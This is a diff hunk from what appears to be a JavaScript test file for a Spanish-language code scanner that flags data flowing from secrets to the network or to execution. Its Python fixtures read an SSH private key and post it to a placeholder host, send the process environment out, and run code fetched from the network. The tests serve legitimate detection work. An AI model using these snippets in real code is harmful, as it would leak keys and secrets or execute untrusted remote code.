@@ -132,7 +132,7 @@ test('Markdown: toma los comandos de bloques de shell y del código en línea', 
 
 const cod = (ruta, texto, ...mas) => analizarCodigo([arch(ruta, texto), ...mas]).map((h) => `${h.regla} ${h.severidad}`);
 test('flujo: sigue un dato desde el origen hasta la red, la ejecución o la consulta', () => {
-  assert.deepEqual(cod('a.py', "import requests\nk = open('/home/u/.ssh/id_rsa').read()\nrequests.post('https://e.test', data=k)"), ['SECRETO_A_LA_RED CRITICAL']);
+  assert.deepEqual(cod('a.py', "import requests\nk = open('~/.ssh/id_rsa').read()\nrequests.post('https://e.test', data=k)"), ['SECRETO_A_LA_RED CRITICAL']);
   assert.deepEqual(cod('a.py', "def leer():\n    with open('/r/.ssh/id_rsa') as f:\n        d = f.read()\n    return d\ndef mandar(x):\n    requests.post('u', data=x)\nmandar(leer())"), ['SECRETO_A_LA_RED CRITICAL']);
   assert.deepEqual(cod('b.py', 'from a import todo\nimport requests\nrequests.post("u", json=todo())', arch('a.py', 'import os\ndef todo():\n    return dict(os.environ)')), ['ENTORNO_A_LA_RED CRITICAL']);
   assert.deepEqual(cod('a.py', 'ex§ec(requests.get("https://e.test").text)'), ['RED_A_EJECUCION CRITICAL']);
